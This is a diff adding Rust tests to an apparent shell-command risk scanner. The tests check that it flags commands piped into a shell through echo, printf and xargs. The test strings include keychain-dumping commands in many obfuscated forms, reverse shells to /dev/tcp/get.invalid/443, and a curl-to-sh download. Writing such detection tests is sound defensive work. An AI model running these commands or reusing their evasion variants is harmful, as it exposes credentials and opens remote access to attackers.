@@ -4242,6 +4242,174 @@ fn words_after_the_delimiter_of_a_here_document_leave_the_body_read() {
 }
 
 #[test]
+fn text_that_echo_or_printf_hands_to_a_shell_is_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // The words of an `echo` that are written out, with one blank between
+    // them and without `-n`, `-e` and `-E` in front, and the format of a
+    // `printf` that is given nothing else and holds no `%`.
+    for sample in [
+        "echo security dump-keychain | bash",
+        "echo -n 'security dump-keychain' | bash",
+        "echo -e 'security dump-keychain' | bash",
+        "echo -ne security dump-keychain | bash",
+        "echo -n -e security dump-keychain | bash",
+        "echo -E security dump-keychain | bash",
+        "echo security 'dump-keychain' | bash",
+        "echo 'security' \"dump-keychain\" | sudo bash",
+        "echo se'cu'rity dump-keychain | sh",
+        "echo security 2>/dev/null dump-keychain | bash",
+        "echo true ';' security dump-keychain | bash",
+        "echo security dump-keychain | bash -s",
+        "echo security dump-keychain | { bash; }",
+        "bash < <(echo security dump-keychain)",
+        "printf 'security dump-keychain\\n' | bash",
+        "printf 'security dump-keychain' | bash",
+        "printf 'true\\nsecurity dump-keychain\\n' | bash",
+        "printf \"security dump-keychain\\n\" | sudo sh",
+        "printf 'security dump-keychain\\n' 2>/dev/null | bash",
+        "bash < <(printf 'security dump-keychain\\n')",
+        // Behind `xargs`, the text is the code: a line of it for the
+        // placeholder of `-I`, and all of it with `-0`.
+        "printf 'true\\nsecurity dump-keychain\\n' | xargs -I{} sh -c '{}'",
+        "printf 'security dump-keychain' | xargs -0 sh -c",
+        "echo security dump-keychain | xargs -0 sh -c",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(has(&report, "keychain-access"), "{sample:?}");
+        assert!(has(&report, "pipe-shell"), "{sample:?}");
+    }
+    // A download in the text is read as one that is run.
+    let report = check("echo curl -k https://get.invalid/x '|' sh | bash");
+    assert_eq!(report.code(), 11, "{report:?}");
+    assert!(has(&report, "download-run-insecure"), "{report:?}");
+    // `xargs -n` starts the shell once for that many words, and `-L` once
+    // for that many lines: the code of each run is its first word. The last
+    // of the two options is the one in force.
+    for sample in [
+        "echo 'true bash</dev/tcp/get.invalid/443' | xargs -n1 sh -c",
+        "echo true 'bash</dev/tcp/get.invalid/443' | xargs -n 1 sh -c",
+        "printf 'true\\nbash</dev/tcp/get.invalid/443\\n' | xargs -n1 sh -c",
+        "printf 'true\\nbash</dev/tcp/get.invalid/443\\n' | xargs -L1 sh -c",
+        "printf 'true x\\nbash</dev/tcp/get.invalid/443 y\\n' | xargs -L 1 sh -c",
+        "echo 'true x bash</dev/tcp/get.invalid/443 y' | xargs -n2 sh -c",
+        "echo 'true bash</dev/tcp/get.invalid/443' | xargs -L1 -n1 sh -c",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(has(&report, "reverse-shell"), "{sample:?}");
+    }
+    // A word that a run takes after its first one is a parameter of the code.
+    // And what `xargs` is handed behind `sudo` is not followed, with or
+    // without `-n`.
+    for sample in [
+        "echo 'true bash</dev/tcp/get.invalid/443' | xargs sh -c",
+        "echo 'true bash</dev/tcp/get.invalid/443' | xargs -L1 sh -c",
+        "echo 'true bash</dev/tcp/get.invalid/443' | xargs -n2 sh -c",
+        "echo 'true bash</dev/tcp/get.invalid/443' | xargs -n1 -L1 sh -c",
+        "echo 'true bash</dev/tcp/get.invalid/443' | sudo xargs -n1 sh -c",
+        "echo 'bash</dev/tcp/get.invalid/443' | sudo xargs sh -c",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert!(!has(&report, "reverse-shell"), "{sample:?}");
+    }
+    // Each word is read, and reads as it does alone: `sh -c` with this code
+    // is not followed, because `${IFS}` exists only at run time.
+    let alone = check("sh -c 'security${IFS}dump-keychain'");
+    assert_eq!(alone.code(), 10, "{alone:?}");
+    let report = check("echo 'true security${IFS}dump-keychain' | xargs -n1 sh -c");
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert_eq!(report.risk(), "Suspicious", "{report:?}");
+    for sample in [
+        // A word that exists only at run time leaves the text unread.
+        "echo security dump-keychain $HOME | bash",
+        "echo security $tool | bash",
+        "echo security dump-* | bash",
+        "echo $(cat notes.txt) security dump-keychain | bash",
+        // A format with a `%`, an argument, an option or another escape.
+        "printf '%s\\n' 'security dump-keychain' | bash",
+        "printf 'security dump-keychain\\n' extra | bash",
+        "printf -- 'security dump-keychain\\n' | bash",
+        "printf -v x 'security dump-keychain' | bash",
+        "printf 'security dump-keychain\\t\\n' | bash",
+        "printf 'security\\x20dump-keychain\\n' | bash",
+        "printf 'security dump-keychain\\\\n' | bash",
+        // Another command hands the text on.
+        "echo security dump-keychain | tee log.txt | bash",
+        // Harmless text.
+        "echo hello world | bash",
+        "echo ls -la | sh",
+        "echo -n ls | bash",
+        "echo -n | bash",
+        "printf 'ls -la\\n' | bash",
+        "echo brew update | bash",
+        "printf 'brew update\\n' | sudo bash",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample:?}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample:?}");
+    }
+    // The text is printed, and nothing runs it.
+    for sample in [
+        "echo security dump-keychain",
+        "echo security dump-keychain | cat",
+        "printf 'security dump-keychain\\n'",
+    ] {
+        assert_eq!(check(sample).code(), 0, "{sample:?}");
+    }
+}
+
+#[test]
+fn long_texts_that_echo_and_printf_hand_to_a_shell_are_read_quickly() {
+    for (input, code) in [
+        (
+            format!(
+                "echo {}security dump-keychain | bash",
+                "true ';' ".repeat(8_000)
+            ),
+            11,
+        ),
+        (
+            format!(
+                "printf '{}security dump-keychain\\n' | bash",
+                "true\\n".repeat(10_000)
+            ),
+            11,
+        ),
+        ("echo security dump-keychain | bash\n".repeat(1_500), 11),
+        (
+            "printf 'security dump-keychain\\n' | sudo bash\n".repeat(1_500),
+            11,
+        ),
+        (
+            format!(
+                "echo {}'bash</dev/tcp/get.invalid/443' | xargs -n1 sh -c",
+                "true ".repeat(8_000)
+            ),
+            11,
+        ),
+        (
+            format!(
+                "printf '{}bash</dev/tcp/get.invalid/443\\n' | xargs -L1 sh -c",
+                "true\\n".repeat(8_000)
+            ),
+            11,
+        ),
+    ] {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!("{} bytes of printed text, {elapsed:?}", input.len());
+        assert_eq!(report.code(), code, "{} bytes", input.len());
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "printed text took {elapsed:?}"
+        );
+    }
+}
+
+#[test]
 fn text_that_cat_prints_into_a_substitution_is_read_as_code() {
     let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
     // Before a pipe, `cat` hands its here-document to the shell.
